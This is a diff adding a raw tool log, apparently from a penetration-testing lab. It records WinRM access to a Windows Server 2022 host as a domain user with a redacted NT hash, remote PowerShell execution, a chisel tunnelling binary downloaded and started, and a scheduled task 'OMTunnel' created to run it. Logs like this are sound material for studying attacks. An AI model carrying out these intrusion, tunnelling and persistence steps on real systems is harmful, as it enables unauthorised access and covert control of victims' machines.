@@ -1,0 +1,33 @@
+=== test net ===
+WINRM                    10.1.6.3        5985   MSGSRV01         [*] Windows Server 2022 Build 20348 (name:MSGSRV01) (domain:sern.local) 
+WINRM                    10.1.6.3        5985   MSGSRV01         [+] sern.local\moeka:<REDACTED_NT_HASH> (Pwn3d!)
+WINRM                    10.1.6.3        5985   MSGSRV01         [+] Executed command (shell type: powershell)
+WINRM                    10.1.6.3        5985   MSGSRV01         True
+=== download ===
+WINRM                    10.1.6.3        5985   MSGSRV01         [*] Windows Server 2022 Build 20348 (name:MSGSRV01) (domain:sern.local) 
+WINRM                    10.1.6.3        5985   MSGSRV01         [+] sern.local\moeka:<REDACTED_NT_HASH> (Pwn3d!)
+WINRM                    10.1.6.3        5985   MSGSRV01         [+] Executed command (shell type: powershell)
+WINRM                    10.1.6.3        5985   MSGSRV01         
+WINRM                    10.1.6.3        5985   MSGSRV01         FullName                    Length
+WINRM                    10.1.6.3        5985   MSGSRV01         --------                    ------
+WINRM                    10.1.6.3        5985   MSGSRV01         C:\Users\moeka\chisel.exe 12092416
+WINRM                    10.1.6.3        5985   MSGSRV01         
+=== start chisel ===
+WINRM                    10.1.6.3        5985   MSGSRV01         [*] Windows Server 2022 Build 20348 (name:MSGSRV01) (domain:sern.local) 
+WINRM                    10.1.6.3        5985   MSGSRV01         [+] sern.local\moeka:<REDACTED_NT_HASH> (Pwn3d!)
+WINRM                    10.1.6.3        5985   MSGSRV01         [+] Executed command (shell type: powershell)
+WINRM                    10.1.6.3        5985   MSGSRV01         
+WINRM                    10.1.6.3        5985   MSGSRV01           Id ProcessName
+WINRM                    10.1.6.3        5985   MSGSRV01           -- -----------
+WINRM                    10.1.6.3        5985   MSGSRV01         1532 chisel
+WINRM                    10.1.6.3        5985   MSGSRV01         
+WINRM                    10.1.6.3        5985   MSGSRV01         [*] Windows Server 2022 Build 20348 (name:MSGSRV01) (domain:sern.local) 
+WINRM                    10.1.6.3        5985   MSGSRV01         [+] sern.local\moeka:<REDACTED_NT_HASH> (Pwn3d!)
+WINRM                    10.1.6.3        5985   MSGSRV01         [+] Executed command (shell type: powershell)
+WINRM                    10.1.6.3        5985   MSGSRV01         [-] Access denied
+WINRM                    10.1.6.3        5985   MSGSRV01         [*] Windows Server 2022 Build 20348 (name:MSGSRV01) (domain:sern.local) 
+WINRM                    10.1.6.3        5985   MSGSRV01         [+] sern.local\moeka:<REDACTED_NT_HASH> (Pwn3d!)
+WINRM                    10.1.6.3        5985   MSGSRV01         [+] Executed command (shell type: powershell)
+WINRM                    10.1.6.3        5985   MSGSRV01         [-] WARNING: The task is registered, but may fail to start. Batch logon privilege needs to be enabled for the task principal.
+WINRM                    10.1.6.3        5985   MSGSRV01         [-] System.Management.Automation.RemoteException
+WINRM                    10.1.6.3        5985   MSGSRV01         SUCCESS: Attempted to run the scheduled task "OMTunnel".
